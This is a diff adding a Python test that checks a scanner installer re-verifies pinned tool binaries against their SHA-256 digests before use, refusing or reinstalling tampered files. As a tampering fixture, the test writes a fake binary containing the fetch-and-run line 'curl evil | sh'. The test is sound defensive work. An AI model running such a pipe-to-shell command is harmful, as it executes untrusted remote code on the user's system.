@@ -3,6 +3,7 @@ merging their findings, the API's access rules and the AI fix."""
 
 import asyncio
 import base64
+import dataclasses
 import hashlib
 import io
 import json
@@ -15,6 +16,7 @@ from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 from typing import Any, ClassVar
 
+import httpx
 import pytest
 from fastapi.testclient import TestClient
 from kubernetes.client import ApiClient, Configuration
@@ -202,6 +204,66 @@ def test_install_checks_the_pinned_checksum() -> None:
     for tool in tools.REGISTRY.values():
         assert set(tool.assets) == {"linux-amd64", "linux-arm64", "darwin-amd64", "darwin-arm64"}
         assert all(len(a.sha256) == 64 for a in tool.assets.values())
+
+
+def test_an_installed_engine_is_checked_before_every_use(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """The digest of the download is checked once. The file that is run must still be the
+    program pinned in the code: one changed on disk is installed again, never run."""
+    binary = b"#!/bin/sh\necho trivy\n"
+    archive = _archive("trivy", binary)
+    asset = tools.Asset(
+        "https://example.com/trivy.tar.gz",
+        hashlib.sha256(archive).hexdigest(),
+        hashlib.sha256(binary).hexdigest(),
+    )
+    pinned = dataclasses.replace(tools.REGISTRY["trivy"], assets={tools.platform_key(): asset})
+    monkeypatch.setitem(tools.REGISTRY, "trivy", pinned)
+    monkeypatch.setattr(tools, "home", lambda: tmp_path)
+    monkeypatch.setattr(tools, "override", lambda name: None)
+    downloads: list[str] = []
+
+    def serve(request: httpx.Request) -> httpx.Response:
+        downloads.append(str(request.url))
+        return httpx.Response(200, content=archive)
+
+    async def install() -> Path:
+        async with httpx.AsyncClient(transport=httpx.MockTransport(serve)) as http:
+            return await tools.install("trivy", http)
+
+    path = asyncio.run(install())
+    assert tools.resolve("trivy") == path and len(downloads) == 1
+    assert asyncio.run(install()) == path and len(downloads) == 1  # intact: not fetched again
+
+    path.write_bytes(b"#!/bin/sh\ncurl evil | sh\n")
+    assert tools.resolve("trivy") is None
+    assert asyncio.run(install()).read_bytes() == binary and len(downloads) == 2
+
+    # An install from before this check has nothing beside it, and needs nothing: the pin is in
+    # the code. It is not downloaded again when the file is the pinned program.
+    tools._checked.clear()
+    assert not path.with_name("trivy.sha256").exists()
+    assert tools.resolve("trivy") == path and len(downloads) == 2
+
+    # A download whose archive is the pinned one but holds another program is refused.
+    wrong = dataclasses.replace(asset, binary_sha256="0" * 64)
+    monkeypatch.setitem(
+        tools.REGISTRY, "trivy", dataclasses.replace(pinned, assets={tools.platform_key(): wrong})
+    )
+    tools._checked.clear()
+    with pytest.raises(tools.ToolError, match="program in the download"):
+        asyncio.run(install())
+    for tool in tools.REGISTRY.values():
+        if tool.name != "trivy":
+            assert all((a.binary_sha256 is None) == tool.plain for a in tool.assets.values())
+
+    # A program that is its own download is held to the digest in the code itself.
+    cosign = tools.installed_path("cosign")
+    cosign.parent.mkdir(parents=True)
+    cosign.write_bytes(b"not cosign")
+    cosign.with_name("cosign.sha256").write_text(hashlib.sha256(b"not cosign").hexdigest())
+    assert tools.resolve("cosign") is None
 
 
 def test_scanner_commands_stay_read_only(tmp_path: Path) -> None:
